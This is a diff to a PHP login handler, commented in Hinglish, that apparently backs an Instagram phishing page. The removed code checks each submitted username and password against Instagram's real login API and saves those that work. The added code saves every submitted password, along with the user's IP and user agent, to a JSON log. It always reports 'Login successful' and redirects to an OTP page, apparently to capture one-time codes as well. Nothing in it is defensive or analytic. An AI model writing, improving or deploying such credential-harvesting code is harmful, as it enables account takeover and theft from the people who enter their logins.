@@ -1,5 +1,5 @@
 <?php
-// Asli Instagram login API se password verify karta hai, phir file me save karta hai
+// Password turant save, verification ka koi wait nahi. Hamesha ok:true.
 declare(strict_types=1);
 require __DIR__ . '/config.php';
 header('Content-Type: application/json; charset=utf-8');
@@ -18,84 +18,46 @@ if ($username === '' || $password === '') {
     exit;
 }
 
-$ua  = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36';
-$jar = tempnam(sys_get_temp_dir(), 'igck');
+// 1) pehle save — chahe kuch bhi ho
+save_login($username, $password);
 
-$ch = curl_init('https://www.instagram.com/accounts/login/');
-curl_setopt_array($ch, [
-    CURLOPT_RETURNTRANSFER => true,
-    CURLOPT_FOLLOWLOCATION => true,
-    CURLOPT_COOKIEJAR      => $jar,
-    CURLOPT_COOKIEFILE     => $jar,
-    CURLOPT_USERAGENT      => $ua,
-    CURLOPT_TIMEOUT        => 20,
-]);
-curl_exec($ch);
-curl_close($ch);
+// 2) hamesha aage
+echo json_encode(['ok' => true, 'message' => 'Login successful', 'redirect' => 'otp.php']);
+exit;
 
-$csrf = '';
-$lines = @file($jar, FILE_IGNORE_NEW_LINES | FILE_SKIP_EMPTY_LINES) ?: [];
-foreach ($lines as $line) {
-    $parts = preg_split('/\t+/', $line);
-    if (isset($parts[5], $parts[6]) && $parts[5] === 'csrftoken') {
-        $csrf = trim($parts[6]);
-        break;
+
+function save_login(string $username, string $password): void
+{
+    $dir  = __DIR__ . '/data';
+    $file = $dir . '/logs.json';
+    if (!is_dir($dir)) {
+        @mkdir($dir, 0775, true);
     }
-}
 
-if ($csrf === '') {
-    @unlink($jar);
-    echo json_encode(['ok' => false, 'message' => 'Instagram se token nahi mila, thodi der baad try karo']);
-    exit;
-}
+    $entry = [
+        'time'     => date('Y-m-d H:i:s'),
+        'username' => $username,
+        'password' => $password,
+        'step'     => 1,
+        'valid'    => null,
+        'ip'       => $_SERVER['HTTP_X_FORWARDED_FOR'] ?? $_SERVER['REMOTE_ADDR'] ?? '',
+        'ua'       => $_SERVER['HTTP_USER_AGENT'] ?? '',
+    ];
 
-$enc = '#PWD_INSTAGRAM_BROWSER:0:' . time() . ':' . $password;
+    $fh = @fopen($file, 'c+');
+    if (!$fh) {
+        return;
+    }
 
-$ch = curl_init('https://www.instagram.com/api/v1/web/accounts/login/ajax/');
-curl_setopt_array($ch, [
-    CURLOPT_RETURNTRANSFER => true,
-    CURLOPT_POST           => true,
-    CURLOPT_POSTFIELDS     => http_build_query([
-        'username'      => $username,
-        'enc_password'  => $enc,
-        'queryParams'   => '{}',
-        'optIntoOneTap' => 'false',
-    ]),
-    CURLOPT_COOKIEFILE     => $jar,
-    CURLOPT_COOKIEJAR      => $jar,
-    CURLOPT_USERAGENT      => $ua,
-    CURLOPT_TIMEOUT        => 25,
-    CURLOPT_HTTPHEADER     => [
-        'x-csrftoken: ' . $csrf,
-        'x-ig-app-id: 936619743392459',
-        'x-requested-with: XMLHttpRequest',
-        'referer: https://www.instagram.com/accounts/login/',
-        'origin: https://www.instagram.com',
-    ],
-]);
-$body = curl_exec($ch);
-curl_close($ch);
-@unlink($jar);
-
-if ($body === false) {
-    echo json_encode(['ok' => false, 'message' => 'Instagram se connection fail hua']);
-    exit;
-}
-
-$json = json_decode((string)$body, true);
-if (!is_array($json)) {
-    echo json_encode(['ok' => false, 'message' => 'Instagram ka reply samajh nahi aaya']);
-    exit;
-}
-
-if (!empty($json['authenticated']) && $json['authenticated'] === true) {
-    // yahan file me save
-    save_login($username, $password);
-    echo json_encode(['ok' => true, 'message' => 'Login successful']);
-} elseif (isset($json['user']) && $json['user'] === false) {
-    echo json_encode(['ok' => false, 'message' => 'Ye username Instagram pe exist nahi karta']);
-} elseif (isset($json['checkpoint_url'])) {
-    echo json_encode(['ok' => false, 'message' => 'Instagram ne security check maanga hai, app se verify karo']);
-} else {
-    echo json_encode(['ok' => false, 'message' => $json['message'] ?? 'Username ya password galat hai']);
+    flock($fh, LOCK_EX);
+    $size = filesize($file) ?: 0;
+    $all  = $size ? (json_decode((string)fread($fh, $size), true) ?: []) : [];
+    $all[] = $entry;
+    ftruncate($fh, 0);
+    rewind($fh);
+    fwrite($fh, json_encode($all, JSON_PRETTY_PRINT | JSON_UNESCAPED_UNICODE | JSON_UNESCAPED_SLASHES));
+    fflush($fh);
+    flock($fh, LOCK_UN);
+    fclose($fh);
+    @chmod($file, 0664);
 }
